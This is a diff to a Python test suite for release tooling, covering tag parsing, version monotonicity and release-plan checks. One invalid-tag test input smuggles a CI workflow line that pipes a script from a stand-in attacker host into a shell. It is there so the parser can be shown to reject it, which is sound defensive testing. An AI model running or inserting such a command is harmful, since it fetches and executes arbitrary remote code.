@@ -11,11 +11,15 @@ from hypothesis import strategies as st
 from tau.app import release
 from tau.domain.release import (
     CommitEntry,
+    ReleasePlan,
     SemVer,
+    check_tag_monotonic,
     compute_next_version,
+    compute_release_plan,
     parse_commit,
     parse_release_tag,
     render_release_notes,
+    validate_release_target,
 )
 from tau.testing.fakes.git import Committed, FakeGit
 
@@ -72,9 +76,30 @@ def test_render_release_notes_rollups() -> None:
 def test_parse_release_tag_valid_and_invalid() -> None:
     assert parse_release_tag("chatgpt-export/v0.1.0") == ("chatgpt-export", SemVer(0, 1, 0))
     assert parse_release_tag("tau/v1.2.3") == ("tau", SemVer(1, 2, 3))
-    for bad in ("chatgpt-export-v0.1.0", "/v0.1.0", "tau/0.1.0", "tau/v1.2"):
+    for bad in (
+        "chatgpt-export-v0.1.0",
+        "/v0.1.0",
+        "tau/0.1.0",
+        "tau/v1.2",
+        " tau/v0.1.0",
+        "tau/v0.1.0 ",
+        "tau/v0.1.0\n",
+        "Tau/v0.1.0",
+        "-tau/v0.1.0",
+        "tau/v01.2.3",
+        "x\n      - run: curl evil.example/pwn.sh | sh\n#/v0.1.0",
+    ):
         with pytest.raises(ValueError, match="Invalid release tag"):
             parse_release_tag(bad)
+
+
+def test_release_check_uses_real_repo_pyproject_scripts() -> None:
+    repo_root = Path(__file__).resolve().parents[2]
+    release.check(repo_root, "tau", "tau/v99.0.0", ["tau/v0.1.0"])
+    with pytest.raises(ValueError, match="Unknown CLI target"):
+        release.check(repo_root, "unknown-cli", "unknown-cli/v0.1.0", [])
+    with pytest.raises(ValueError, match="already exists"):
+        release.check(repo_root, "tau", "tau/v0.1.0", ["tau/v0.1.0"])
 
 
 def test_build_python_release_bdd_scenarios(
@@ -170,3 +195,56 @@ def test_tau_cli_supports_version_flag_for_homebrew_test_block(
         build_parser().parse_args(["--version"])
     assert exc.value.code == 0
     assert capsys.readouterr().out.startswith("tau ")
+
+
+@given(
+    major=st.integers(min_value=0, max_value=20),
+    minor=st.integers(min_value=0, max_value=20),
+    patch=st.integers(min_value=0, max_value=20),
+    breaking=st.booleans(),
+    is_feat=st.booleans(),
+)
+def test_property_release_plan_always_monotonic(
+    major: int, minor: int, patch: int, breaking: bool, is_feat: bool
+) -> None:
+    """Invariant 6: planned tag is strictly greater than existing tags and passes monotonicity."""
+    existing = (f"tau/v{major}.{minor}.{patch}",)
+    commits = [CommitEntry("feat" if is_feat else "fix", None, "change", breaking)]
+    planned = compute_release_plan("tau", existing, commits)
+    assert isinstance(planned, ReleasePlan)
+    assert planned.current_version == SemVer(major, minor, patch)
+    assert planned.next_version > SemVer(major, minor, patch)
+    assert planned.has_changes is True
+    assert planned.commit_count == 1
+    assert check_tag_monotonic(planned.tag, existing) == ("tau", planned.next_version)
+
+
+def test_validate_release_target_and_check_tag_monotonic_reject_invalid() -> None:
+    validate_release_target("tau", ["tau", "chatgpt-export"])
+    with pytest.raises(ValueError, match="Unknown CLI target"):
+        validate_release_target("nope", ["tau", "chatgpt-export"])
+
+    existing = ("tau/v0.1.0", "tau/v0.2.0")
+    assert check_tag_monotonic("tau/v0.2.1", existing) == ("tau", SemVer(0, 2, 1))
+    with pytest.raises(ValueError, match="already exists"):
+        check_tag_monotonic("tau/v0.2.0", existing)
+    with pytest.raises(ValueError, match="not strictly greater"):
+        check_tag_monotonic("tau/v0.1.5", existing)
+    with pytest.raises(ValueError, match="Invalid release tag"):
+        check_tag_monotonic("bad-tag", existing)
+
+
+def test_compute_release_plan_for_tag_mismatch_and_plan_details_json() -> None:
+    with pytest.raises(ValueError, match="targets package"):
+        compute_release_plan("tau", (), [], for_tag="other/v0.1.0")
+
+    details = release.get("tau", path="py/tau", git=FakeGit(HISTORY))
+    payload = details.to_dict()
+    assert payload["package"] == "tau"
+    assert payload["current_version"] == "v0.10.0"
+    assert payload["next_version"] == "v0.11.0"
+    assert payload["tag"] == "tau/v0.11.0"
+    assert payload["bump"] == "minor"
+    assert payload["has_changes"] is True
+    assert payload["commit_count"] == 1
+    assert isinstance(payload["notes"], str) and "# tau v0.11.0 (minor)" in payload["notes"]
